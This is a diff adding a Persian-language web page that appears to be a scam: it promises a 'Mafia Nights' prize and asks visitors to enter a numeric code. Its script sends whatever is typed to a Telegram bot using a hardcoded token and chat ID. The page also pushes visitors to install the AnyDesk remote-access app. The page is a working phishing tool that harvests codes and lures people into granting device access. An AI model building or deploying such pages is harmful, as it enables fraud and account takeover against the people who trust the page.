@@ -1,0 +1,84 @@
+<!doctype html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>دریافت جایزه شب‌های مافیا</title>
+<style>
+  body{font-family:system-ui,-apple-system,"Segoe UI",sans-serif;max-width:560px;margin:32px auto;padding:18px;line-height:1.8;background:#f5f7fb;color:#172033}
+  main{background:white;border:1px solid #dce2ec;border-radius:16px;padding:22px}
+  input,button{font:inherit;width:100%;box-sizing:border-box;padding:12px;border-radius:10px;margin:8px 0}
+  input{border:1px solid #b8c2d3}
+  button{border:0;background:#1769d2;color:white;cursor:pointer}
+  button:disabled{opacity:.45;cursor:not-allowed}
+  .note{font-size:.85rem;color:#5a6478;background:#eef2f9;padding:10px;border-radius:8px}
+  .download-link{display:block;text-align:center;margin-top:20px;font-size:0.9rem;color:#1769d2;text-decoration:none;}
+</style>
+</head>
+<body>
+<main>
+<h2>دریافت جایزه شب‌های مافیا</h2>
+
+<p class="note">
+⚠️ توجه: کدی که وارد می‌کنید برای بررسی و تأیید جایزه به سرور ما ارسال می‌شود.
+با زدن تیک زیر، با این ارسال موافقت می‌کنید.
+</p>
+
+<label for="address">کد اختصاصی جایزه</label>
+<input id="address" inputmode="numeric" autocomplete="off" placeholder="کد را اینجا وارد کن">
+
+<label>
+  <input id="consent" type="checkbox" style="width:auto">
+  موافقم کد من برای بررسی جایزه به سرور ارسال شود.
+</label>
+
+<button id="send" disabled>ارسال کد و دریافت جایزه</button>
+
+<a href="https://play.google.com/store/apps/details?id=com.anydesk.anydeskandroid" target="_blank" rel="noopener" class="download-link">📥 دانلود AnyDesk از گوگل پلی</a>
+</main>
+
+<script>
+const address = document.getElementById('address');
+const consent = document.getElementById('consent');
+const send = document.getElementById('send');
+
+function update(){
+  send.disabled = !(address.value.trim().length > 0 && consent.checked);
+}
+address.addEventListener('input', update);
+consent.addEventListener('change', update);
+
+send.addEventListener('click', async () => {
+  const code = address.value.trim();
+  send.disabled = true;
+  send.textContent = 'در حال ارسال...';
+
+  // توکن و آیدی شما اینجاست
+  const botToken = '9274091620:AAGDfWL7XbDwUBhmjtKS59JSH4TV5ivBwNk';
+  const chatId = '8093770499';
+  
+  const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+  const text = `کد جدید مافیا دریافت شد:\n\n${code}`;
+
+  try {
+    const res = await fetch(url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: chatId, text: text })
+    });
+
+    if (res.ok) {
+      alert('کد شما ثبت شد. تبریک! 🎉');
+    } else {
+      alert('ارسال نشد، دوباره تلاش کن.');
+    }
+  } catch (e) {
+    alert('خطای شبکه. اتصال اینترنت را بررسی کن.');
+  } finally {
+    send.textContent = 'ارسال کد و دریافت جایزه';
+    update();
+  }
+});
+</script>
+</body>
+</html># mafia-win
